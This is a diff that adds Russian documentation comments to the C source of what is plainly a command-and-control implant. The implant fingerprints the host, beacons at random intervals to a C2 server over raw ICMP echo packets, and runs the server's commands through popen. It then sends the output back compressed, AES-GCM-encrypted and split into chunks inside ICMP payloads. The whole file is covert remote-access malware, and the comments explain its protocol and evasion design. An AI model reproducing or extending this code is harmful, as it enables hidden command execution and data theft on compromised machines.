@@ -41,6 +41,11 @@ struct Config {
 	int compression_level;
 };
 
+/*
+ * Вычисляет уникальный идентификатор устройства
+ * Это FNV-1a хэш /etc/machine-id и DMI данных продукта, для одного устройства
+ * он стабилен между запусками и для разных устройств отличается
+ */
 uint64_t get_device_id() {
 
 	const char *paths[] = {
@@ -77,6 +82,12 @@ uint64_t get_device_id() {
 
 }
 
+/*
+ * Считает контрольную сумму ICMP пакета по алгоритму Internet Checksum
+ * data данные для расчёта
+ * length размер данных
+ * Для готового пакета сумма всех слов вместе с контрольной суммой даёт ноль
+ */
 uint16_t calculate_checksum(const unsigned char *data, size_t length) {
 
 	uint32_t checksum = 0;
@@ -98,6 +109,16 @@ uint16_t calculate_checksum(const unsigned char *data, size_t length) {
 
 }
 
+/*
+ * Отправляет ICMP echo request и принимает измененный ответ C2 сервера, отбрасывает стандартный ICMP ответ
+ * destination_ip адрес C2 сервера
+ * sequence номер пакета
+ * data_to_send зашифрованные данные запроса
+ * data_to_send_length размер данных запроса
+ * received_reply буфер для данных принятого ответа
+ * Возвращает длину данных ответа или -1 при таймауте и ошибке
+ * ожидание ответа до 30 секунд
+ */
 ssize_t send_echo_request(struct in_addr destination_ip, uint16_t sequence, const unsigned char *data_to_send, size_t data_to_send_length, unsigned char *received_reply) {
 
 	int fd = socket(AF_INET, SOCK_RAW, IPPROTO_ICMP);
@@ -181,6 +202,12 @@ ssize_t send_echo_request(struct in_addr destination_ip, uint16_t sequence, cons
 	return -1;
 }
 
+/*
+ * Выполняет команду и собирает её вывод
+ * command команда для выполнения
+ * output_length сюда записывается размер вывода
+ * Возвращает буфер с выводом команды или NULL при неудачном запуске
+ */
 unsigned char *execute_task(const char *command, size_t *output_length) {
 
 	FILE *process = popen(command, "r");
@@ -209,6 +236,14 @@ unsigned char *execute_task(const char *command, size_t *output_length) {
 
 }
 
+/*
+ * Сжимает и шифрует сообщение для передачи в payload ICMP
+ * message исходное сообщение
+ * message_length размер сообщения
+ * compression_level коэффициент сжатия Deflate от 0 до 9
+ * data_to_send_length сюда записывается размер результата
+ * Возвращает буфер вида nonce(12) + tag(16) + AES-256-GCM шифртекст или NULL при ошибке
+ */
 unsigned char *compress_encrypt(const unsigned char *message, size_t message_length, int compression_level, size_t *data_to_send_length) {
 
 	uLongf compressed_length = compressBound((uLong)message_length);
@@ -247,6 +282,13 @@ unsigned char *compress_encrypt(const unsigned char *message, size_t message_len
 
 }
 
+/*
+ * Расшифровывает и распаковывает принятый payload
+ * received_data принятые данные вида nonce + tag + шифртекст
+ * received_data_length размер принятых данных
+ * received_message_length сюда записывается размер исходного сообщения
+ * Возвращает буфер с сообщением или NULL при ошибке расшифровки и распаковки
+ */
 unsigned char *decrypt_uncompress(const unsigned char *received_data, size_t received_data_length, size_t *received_message_length) {
 
 	unsigned char nonce[12];
@@ -299,6 +341,15 @@ unsigned char *decrypt_uncompress(const unsigned char *received_data, size_t rec
 
 }
 
+/*
+ * Собирает сообщение протокола формата тип(1) + device_id(8) + тело
+ * message_type тип сообщения
+ * device_id идентификатор клиента
+ * message_body тело сообщения
+ * message_body_length размер тела
+ * message_length сюда записывается размер сообщения
+ * Возвращает буфер с сообщением
+ */
 unsigned char *build_message(uint8_t message_type, uint64_t device_id, const unsigned char *message_body, size_t message_body_length, size_t *message_length) {
 
 	size_t result_length = 1 + sizeof(device_id) + message_body_length;
@@ -317,6 +368,16 @@ unsigned char *build_message(uint8_t message_type, uint64_t device_id, const uns
 
 }
 
+/*
+ * Разбирает принятое сообщение протокола
+ * received_message сообщение для разбора
+ * received_message_length размер сообщения
+ * received_message_type сюда записывается тип сообщения
+ * device_id сюда записывается идентификатор отправителя
+ * received_message_body сюда записывается буфер тела сообщения
+ * received_message_body_length сюда записывается размер тела
+ * Возвращает 0 при успехе или -1 при слишком коротком сообщении
+ */
 int parse_message(const unsigned char *received_message, size_t received_message_length, uint8_t *received_message_type, uint64_t *device_id, unsigned char **received_message_body, size_t *received_message_body_length) {
 
 	if (received_message_length < 1 + sizeof(uint64_t)) {
@@ -347,6 +408,13 @@ struct ChunkedTransfer {
 	unsigned char *task_output;
 };
 
+/*
+ * Создаёт состояние чанковой передачи для результата задачи
+ * task_output результат команды
+ * task_output_length размер результата
+ * Число чанков считается как ceil(размер / MAX_CHUNK_SIZE), в самом коде просто через математику
+ * Возвращает состояние передачи
+ */
 struct ChunkedTransfer *start_chunked_transfer(unsigned char *task_output, size_t task_output_length) {
 
 	struct ChunkedTransfer *transfer = malloc(sizeof(struct ChunkedTransfer));
@@ -364,6 +432,13 @@ struct ChunkedTransfer *start_chunked_transfer(unsigned char *task_output, size_
 
 }
 
+/*
+ * Собирает манифест чанковой передачи
+ * transfer состояние передачи
+ * chunk_announcement_body_length сюда записывается размер манифеста
+ * Манифест это transfer_id(4) + число чанков(4) + полный размер(4) в big-endian
+ * Возвращает буфер с манифестом
+ */
 unsigned char *build_chunked_transfer_announcement(const struct ChunkedTransfer *transfer, size_t *chunk_announcement_body_length) {
 
 	size_t body_length = 12;
@@ -382,6 +457,13 @@ unsigned char *build_chunked_transfer_announcement(const struct ChunkedTransfer 
 
 }
 
+/*
+ * Собирает чанк передачи для next_chunk_index
+ * transfer состояние передачи
+ * chunk_body_length сюда записывается размер чанка
+ * Чанк это transfer_id(4) + индекс(4) + число чанков(4) + CRC32(4) + данные размером до MAX_CHUNK_SIZE
+ * Возвращает буфер с чанком или NULL, если все чанки уже сформированы
+ */
 unsigned char *build_chunk(const struct ChunkedTransfer *transfer, size_t *chunk_body_length) {
 
 	if (transfer->next_chunk_index >= transfer->total_amount_of_chunks) {
@@ -414,6 +496,15 @@ unsigned char *build_chunk(const struct ChunkedTransfer *transfer, size_t *chunk
 
 }
 
+/*
+ * Обрабатывает подтверждение чанка от сервера
+ * transfer состояние передачи
+ * ack_body тело подтверждения
+ * ack_body_length размер тела подтверждения
+ * При совпадении индекс next_chunk_index увеличивается, после подтверждения
+ * последнего чанка передача завершается и освобождается
+ * Возвращает 1 если передача завершена, 0 если есть ещё чанки, -1 при ошибке
+ */
 int handle_ack(struct ChunkedTransfer **transfer, const unsigned char *ack_body, size_t ack_body_length) {
 
 	if (transfer == NULL || *transfer == NULL || ack_body_length < 8) {
@@ -441,6 +532,10 @@ int handle_ack(struct ChunkedTransfer **transfer, const unsigned char *ack_body,
 
 }
 
+/*
+ * Делает случайную паузу между опросами C2 сервера
+ * configuration структура Config из мейна, тут для границ диапазона задержки в секундах
+ */
 void random_poll_delay(const struct Config *configuration) {
 
 	int delay_seconds = configuration->minimum_poll_seconds;
@@ -452,6 +547,16 @@ void random_poll_delay(const struct Config *configuration) {
 
 }
 
+/*
+ * Обрабатывает расшифрованный ответ C2 сервера
+ * reply данные ответа
+ * reply_length размер ответа
+ * device_id идентификатор клиента
+ * transfer состояние чанковой передачи
+ * task_pending_result результат команды, ожидающий отправки
+ * task_pending_result_length размер ожидающего результата
+ * MESSAGE_TASK запускает выполнение команды, MESSAGE_ACK подтверждает чанк, чужой device_id и неизвестные типы игнорируются.
+ */
 void handle_reply(const unsigned char *reply, size_t reply_length, uint64_t device_id, struct ChunkedTransfer **transfer, unsigned char **task_pending_result, size_t *task_pending_result_length) {
 
 	size_t received_message_length = 0;
@@ -487,6 +592,11 @@ void handle_reply(const unsigned char *reply, size_t reply_length, uint64_t devi
 
 }
 
+/*
+ * После запуска вычисляется device_id и отправляется REGISTER, далее с рандомизированным интервалом опрашивается C2
+ * Результат, который не помещается в один пакет, передаётся чанками
+ * Клиент единственный инициатор обмена
+ */
 int main() {
 
 	struct Config configuration = {
